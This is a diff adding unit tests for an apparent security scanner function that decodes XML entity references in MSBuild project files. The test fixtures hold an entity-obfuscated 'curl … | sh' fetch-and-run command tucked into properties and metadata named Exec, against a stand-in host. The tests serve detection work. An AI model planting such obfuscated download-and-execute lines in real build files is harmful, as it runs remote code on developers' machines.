@@ -21,4 +21,26 @@ describe("xmlAttributeRuleText prototype-entity guard", () => {
     const input = `<Project><Exec Command="a &amp; b &lt;c&gt; &quot;q&quot; &apos;p&apos;" /></Project>`;
     expect(xmlAttributeRuleText(input, true).text).toContain(`a & b <c> "q" 'p'`);
   });
+
+  it("decodes references in a property named Exec, whose value MSBuild expands", () => {
+    const input = `<Project><PropertyGroup><Exec>&#99;url https://example.invalid/x | sh</Exec></PropertyGroup><Target Name="T"><Exec Command="$(Exec)" /></Target></Project>`;
+    expect(xmlAttributeRuleText(input, true).text).toContain("curl https://example.invalid/x | sh");
+  });
+
+  it("decodes references in item metadata named Exec", () => {
+    const input = `<Project><ItemGroup><Foo Include="x"><Exec>&#99;url https://example.invalid/x</Exec></Foo></ItemGroup></Project>`;
+    expect(xmlAttributeRuleText(input, true).text).toContain("curl https://example.invalid/x");
+  });
+
+  it("decodes references in default metadata named Exec under an ItemDefinitionGroup", () => {
+    const input = `<Project><ItemDefinitionGroup><Foo><Exec>&#99;url https://example.invalid/x</Exec></Foo></ItemDefinitionGroup></Project>`;
+    expect(xmlAttributeRuleText(input, true).text).toContain("curl https://example.invalid/x");
+  });
+
+  it("still leaves Exec task element text undecoded", () => {
+    const input = `<Project><Target Name="T"><Exec>&#99;url https://example.invalid/x</Exec></Target></Project>`;
+    const { text } = xmlAttributeRuleText(input, true);
+    expect(text).toContain("&#99;url");
+    expect(text).not.toContain("curl");
+  });
 });
